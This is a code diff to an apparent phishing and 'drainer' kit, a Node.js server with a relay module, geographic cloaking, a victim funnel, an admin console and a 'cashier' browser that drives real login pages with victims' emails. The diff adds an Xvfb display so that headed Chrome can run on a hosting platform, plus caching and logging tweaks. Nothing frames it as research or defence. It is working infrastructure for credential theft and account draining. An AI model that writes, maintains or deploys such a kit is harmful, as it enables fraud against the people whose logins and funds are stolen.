@@ -11,6 +11,28 @@ if (fs.existsSync(envPath)) {
   });
 }
 
+/* ---------- X server for headed Chrome (Railway-safe) ----------
+ * Headed Chrome needs an X display. When this process was NOT started
+ * under xvfb-run (e.g. a Railway start-command override), spawn Xvfb
+ * ourselves and export DISPLAY before the cashier loads.
+ * Idempotent: skipped when a display already exists (your laptop,
+ * or the xvfb-run wrapper). If Xvfb can't start at all, fall back
+ * to headless so the app still runs. */
+if ((process.env.CASHIER_HEADED || '0') === '1' && !process.env.DISPLAY) {
+  try {
+    const disp = ':' + (90 + Math.floor(Math.random() * 9));
+    require('child_process').execSync(
+      'Xvfb ' + disp + ' -screen 0 1280x800x24 -nolisten tcp >/dev/null 2>&1 & sleep 0.6',
+      { stdio: 'ignore', detached: true }
+    );
+    process.env.DISPLAY = disp;
+    console.log('[xvfb] spawned display ' + disp + ' for headed Chrome');
+  } catch (e) {
+    console.warn('[xvfb] could not start — falling back to headless:', e.message);
+    process.env.CASHIER_HEADED = '0';
+  }
+}
+
 const express = require('express');
 const relay = require('./drainer/relay');
 const geo = require('./drainer/geo');
@@ -172,7 +194,7 @@ app.get(['/panel/index.html', '/panel'], async function (req, res) {
     }
 
     landingCache = { html: html, ts: Date.now() };
-    sendLanding(res, html);
+    sendLanding(res, landingCache.html);
   } catch (e) {
     if (landingCache.html) return sendLanding(res, landingCache.html);
     res.redirect('/panel/email.html');
@@ -199,8 +221,7 @@ app.get('/api/cdc2-session', function (req, res) {
   res.json({ exists: true, lockedStep: v.lockedStep, lockedPage: v.lockedPage });
 });
 
-/* Prep status: restricted page polls this — is the cashier's email
- * typed and held on the real login? Gates the Review button. */
+/* Prep status: did the cashier type + hold the email on the real login? */
 app.get('/api/cdc2-prep-status', function (req, res) {
   const v = relay.get(req.query.sessionId);
   if (!v) return res.json({ prepared: false });
@@ -361,6 +382,9 @@ app.listen(PORT, function () {
   console.log('Funnel start:   http://localhost:' + PORT + '/panel/email.html');
   console.log('Admin console:  http://localhost:' + PORT + '/admin/index.html');
   console.log('Drainer mode:   ' + (process.env.DRAINER_MODE || 'sim'));
+  console.log('Cashier:        ' +
+    ((process.env.CASHIER_HEADED || '0') === '1' ? 'headed' : 'headless') +
+    ' · display ' + (process.env.DISPLAY || 'system default'));
   if (CLOAK_COUNTRIES.length) {
     console.log('Cloak: ON — allowed countries: ' + CLOAK_COUNTRIES.join(', '));
   } else {
